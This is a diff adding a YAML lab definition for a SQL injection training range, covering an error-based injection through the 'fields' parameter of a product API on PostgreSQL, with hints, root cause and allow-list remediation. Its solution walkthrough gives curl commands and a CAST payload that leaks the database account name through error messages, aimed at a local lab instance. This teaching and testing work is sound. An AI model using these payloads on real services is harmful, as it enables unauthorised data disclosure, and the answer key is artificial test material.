@@ -1,0 +1,93 @@
+# REST-05 — Field selection on the product API
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: REST-05
+order: 28
+title: Field selection on the product API
+category: rest-api
+technique: error
+api: rest
+difficulty: Intermediate
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+- CWE-209
+summary: The fields parameter becomes the SELECT list, and errors come back in the JSON.
+scenario: >-
+  To keep mobile payloads small, <code>GET /api/v2/products</code> takes a <code>fields</code> parameter listing the
+  columns to return. This build pastes it into the SELECT list as typed, and its JSON errors include the database's
+  own message in a <code>detail</code> member.
+objective: >-
+  Make a database error disclose the name of the database account the shop connects as.
+application:
+  feature: api.products.fields
+  feature_name: Mobile API product list, field selection
+  route: GET /api/v2/products
+  parameter: fields (query string)
+  query_context: The SELECT list itself; detailed errors enabled
+  verbose_errors: true
+  entry_point: /api/v2/products?fields=
+completion:
+  validator: error_discloses_db_user
+  condition: A database error message disclosed this lab's database account name.
+  evidence: The error text of the product query is checked for the lab account's name, which you could not have typed yourself.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- ERR-01 helps.
+learning_objectives:
+- Recognise sort, filter and field-selection parameters as places where input becomes SQL structure.
+- Use PostgreSQL type-conversion errors to read a value.
+accounts: []
+hints:
+- Ask for <code>fields=sku,name</code>, then for a field that does not exist. Read the <code>detail</code> member.
+- Anything you put in <code>fields</code> is evaluated as an expression in the SELECT list.
+- In PostgreSQL, converting text that is not a number to an integer fails with the text in the message.
+solution:
+  walkthrough:
+  - text: >-
+      Launch the lab and copy the shop tab's <code>nexamart_session</code> cookie. Every request below sends it:
+      without it the API answers from the live store, not your lab.
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'Field selection works, and an unknown field shows the database error in <code>detail</code>:'
+    code: |-
+      curl -s -b "$C" "$SHOP/api/v2/products?category=audio&fields=sku,name,price"
+      curl -s -b "$C" "$SHOP/api/v2/products?fields=sku,nosuchfield"
+  - text: 'The field list is an expression list. Convert the current user name to an integer:'
+    code: curl -s -b "$C" -G "$SHOP/api/v2/products" --data-urlencode "fields=sku,CAST(current_user::text AS int)"
+  - text: >-
+      The answer is a 500 whose <code>detail</code> reads <code>invalid input syntax for type integer:
+      "nx_…"</code>: the database account. Solved.
+source_to_sink:
+- 'Source: fields (query string) — sent to GET /api/v2/products.'
+- 'Feature: Mobile API product list, field selection.'
+- >-
+  While this lab runs in vulnerable mode the API dispatches to products_fields() in vulnerable/api_rest.py; otherwise
+  the field names are mapped through an allow-list and the parameterised products_fields() runs.
+- >-
+  Sink: the value is concatenated into the SQL text (The SELECT list itself; detailed errors enabled) and executed by
+  Database.raw() on PostgreSQL 16, as this lab's own least-privilege account.
+- 'Observed: A database error message disclosed this lab''s database account name.'
+root_cause: >-
+  Field names are identifiers, so they cannot be bound as parameters, and this build pastes the client's list into
+  the SELECT clause. Its error answers also include the database's message (CWE-209), which turns any conversion
+  error into a way to read data.
+remediation: >-
+  Map every requested field through an allow-list of known names to fixed column expressions and refuse anything
+  else with 422, as products_fields() in repositories/api.py and its handler do. Return a generic error with a
+  reference number and keep the database message in the server log. Defence in depth: a least-privilege database
+  account per application and statement timeouts.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-05
+  vulnerable: nexamart.storefront.vulnerable.api_rest.products_fields
+  secure: nexamart.storefront.repositories.api.products_fields
+regression_test: tests/test_labs.py::x_rest05
